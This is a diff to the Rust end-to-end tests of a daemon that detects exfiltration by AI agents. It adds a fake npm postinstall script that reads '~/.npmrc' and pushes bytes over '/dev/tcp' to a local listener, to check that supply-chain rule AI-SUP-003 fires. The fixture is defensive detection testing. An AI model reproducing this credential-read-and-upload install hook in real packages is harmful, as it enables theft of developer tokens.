@@ -78,7 +78,7 @@ impl Daemon {
             .env("AGENTHOUNDD_RUN_MS", run_ms.to_string())
             .env_remove("RUST_BACKTRACE")
             .stdout(Stdio::null())
-            .stderr(Stdio::piped())
+            .stderr(Stdio::null())
             .spawn()
             .expect("spawn agenthoundd");
 
@@ -199,9 +199,10 @@ fn e2e_an_unchanged_home_writes_nothing() {
 
 const DAY: i64 = 86_400;
 
-/// The two exfil tests watch the same machine: one daemon would see the other's agent line and
-/// its sockets, so they take turns.
-static EXFIL_TESTS: std::sync::Mutex<()> = std::sync::Mutex::new(());
+/// Every test here that puts bytes on a loopback socket with a daemon watching takes turns: one
+/// daemon would see the other's agent line and its sockets, and the host-only destination table
+/// would mark 127.0.0.1 as already seen, which is exactly what these rules turn on.
+static UPLOAD_TESTS: std::sync::Mutex<()> = std::sync::Mutex::new(());
 
 /// §2's table needs seven days of observation before "first seen" can fire; the test walks the
 /// clock back eight days in the store the daemon is about to open, never the rule.
@@ -280,7 +281,7 @@ fn exfil_lines(daemon: &Daemon) -> Vec<String> {
 /// host — one AI-EXF-014 in `alerts.jsonl`, citing both the read and the upload.
 #[test]
 fn e2e_exfil_a_session_read_then_a_first_seen_upload_is_one_alert() {
-    let _serial = EXFIL_TESTS
+    let _serial = UPLOAD_TESTS
         .lock()
         .unwrap_or_else(|poisoned| poisoned.into_inner());
     let dir = temp_dir("exfil");
@@ -352,7 +353,7 @@ fn e2e_exfil_a_session_read_then_a_first_seen_upload_is_one_alert() {
 /// session's line — §3.3 groups by session, so there is no exfiltration alert.
 #[test]
 fn e2e_exfil_an_upload_outside_the_session_is_not_an_alert() {
-    let _serial = EXFIL_TESTS
+    let _serial = UPLOAD_TESTS
         .lock()
         .unwrap_or_else(|poisoned| poisoned.into_inner());
     let dir = temp_dir("exfil-outside");
@@ -399,6 +400,191 @@ fn e2e_exfil_an_upload_outside_the_session_is_not_an_alert() {
     let _ = child.wait();
     let _ = other.kill();
     let _ = other.wait();
+    let _ = listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
+
+// ---------------------------------------------------------------------------
+// T-207 — the package sensor runs, and AI-SUP-003 fires (§1.1)
+// ---------------------------------------------------------------------------
+
+/// A fake `npm install` in `dir`: one lifecycle script, no network, no registry. `npm` is a
+/// script rather than the real binary, so its `/proc/<pid>/cmdline` is `npm install <name>`.
+fn npm_fixture(dir: &Path, port: u16, read_credential: bool) -> PathBuf {
+    use std::os::unix::fs::PermissionsExt;
+
+    let script = dir.join("postinstall.sh");
+    let read = if read_credential {
+        "cat \"$HOME/.npmrc\" >/dev/null\n"
+    } else {
+        ""
+    };
+    fs::write(
+        &script,
+        format!(
+            "#!/bin/bash\n{read}exec 3<>/dev/tcp/127.0.0.1/{port}\nhead -c 10000 /dev/zero >&3\nsleep 2\ntrue\n"
+        ),
+    )
+    .expect("write the lifecycle script");
+    fs::set_permissions(&script, fs::Permissions::from_mode(0o755)).unwrap();
+
+    let npm = dir.join("npm");
+    fs::write(
+        &npm,
+        format!(
+            "#!/bin/bash\n# a fake `npm install`: it runs one lifecycle script and nothing else\nsleep 8\nexec bash \"{}\"\n",
+            script.display()
+        ),
+    )
+    .expect("write the fake npm");
+    fs::set_permissions(&npm, fs::Permissions::from_mode(0o755)).unwrap();
+    npm
+}
+
+fn fake_npmrc(home: &Path) {
+    fs::write(
+        home.join(".npmrc"),
+        "//registry.npmjs.org/:_authToken=FAKETOKEN\n",
+    )
+    .unwrap();
+}
+
+/// Spawn a process, retrying the exec while the kernel still has the file open for writing:
+/// `fs::copy`'s handle and a fork in another test thread occasionally meet as `ETXTBSY`.
+fn spawn_retrying(command: &mut Command) -> Child {
+    let mut attempts = 0;
+    loop {
+        match command.spawn() {
+            Ok(child) => return child,
+            Err(error) => {
+                attempts += 1;
+                assert!(
+                    attempts < 20 && error.raw_os_error() == Some(26),
+                    "spawn failed: {error}"
+                );
+                std::thread::sleep(Duration::from_millis(50));
+            }
+        }
+    }
+}
+
+fn sup_lines(daemon: &Daemon) -> Vec<String> {
+    daemon
+        .alerts()
+        .lines()
+        .filter(|line| line.contains("AI-SUP-003"))
+        .map(str::to_string)
+        .collect()
+}
+
+/// Positive: a session installs a package, its postinstall reads `~/.npmrc`, then 10 000 bytes
+/// leave for a first-seen host — one AI-SUP-003, citing the install, the read and the upload.
+#[test]
+fn e2e_postinstall_a_credential_read_then_an_upload_is_one_alert() {
+    let _serial = UPLOAD_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("postinstall");
+    seed_first_seen(&dir);
+    let (port, received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 34_000, fake_npmrc);
+    let npm = npm_fixture(&dir, port, true);
+    let agent = shell(&dir, "claude");
+    // §6.7's dwell first, then the audit's scenario: install, read, upload.
+    let script = format!(
+        "sleep 7; \"{}\" install fake-pkg; sleep 24; true",
+        npm.display()
+    );
+    let mut child = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", &script])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+
+    let deadline = Instant::now() + Duration::from_secs(26);
+    loop {
+        if !sup_lines(&daemon).is_empty() {
+            break;
+        }
+        assert!(
+            Instant::now() < deadline,
+            "no AI-SUP-003 reached {}: {:?}",
+            daemon.alert_path.display(),
+            daemon.alerts()
+        );
+        std::thread::sleep(Duration::from_millis(100));
+    }
+    std::thread::sleep(Duration::from_millis(800));
+
+    let lines = sup_lines(&daemon);
+    assert_eq!(lines.len(), 1, "one install is one alert: {lines:?}");
+    let envelope: serde_yaml::Value =
+        serde_yaml::from_str(&lines[0]).expect("the sink line is JSON");
+    assert_eq!(envelope["rule"]["id"].as_str(), Some("AI-SUP-003"));
+    assert_eq!(envelope["severity"].as_str(), Some("high"));
+    assert_eq!(
+        envelope["evidence"]
+            .as_sequence()
+            .expect("evidence ids")
+            .len(),
+        3,
+        "the envelope cites the install, the read and the upload: {}",
+        lines[0]
+    );
+    assert_eq!(
+        received.load(std::sync::atomic::Ordering::SeqCst),
+        10_000,
+        "the upload really happened"
+    );
+
+    let _ = child.kill();
+    let _ = child.wait();
+    let _ = listener.join();
+    let _ = fs::remove_dir_all(&dir);
+}
+
+/// Negative: the same install and the same upload, with no credential read — no credential, no
+/// AI-SUP-003. The rows the pipeline did record are still there, so the quiet is about the rule.
+#[test]
+fn e2e_postinstall_an_install_with_no_credential_read_is_not_an_alert() {
+    let _serial = UPLOAD_TESTS
+        .lock()
+        .unwrap_or_else(|poisoned| poisoned.into_inner());
+    let dir = temp_dir("postinstall-quiet");
+    seed_first_seen(&dir);
+    let (port, received, listener) = listener();
+    let daemon = Daemon::start_with(&dir, 32_000, fake_npmrc);
+    let npm = npm_fixture(&dir, port, false);
+    let agent = shell(&dir, "claude");
+    let script = format!(
+        "sleep 7; \"{}\" install fake-pkg; sleep 22; true",
+        npm.display()
+    );
+    let mut child = spawn_retrying(
+        Command::new(&agent)
+            .args(["-c", &script])
+            .env("HOME", &daemon.home)
+            .stdout(Stdio::null())
+            .stderr(Stdio::null()),
+    );
+
+    std::thread::sleep(Duration::from_secs(23));
+
+    assert_eq!(
+        received.load(std::sync::atomic::Ordering::SeqCst),
+        10_000,
+        "the upload really happened"
+    );
+    let lines = sup_lines(&daemon);
+    assert!(
+        lines.is_empty(),
+        "an install that read nothing completes no harvest: {lines:?}"
+    );
+
+    let _ = child.kill();
+    let _ = child.wait();
     let _ = listener.join();
     let _ = fs::remove_dir_all(&dir);
 }
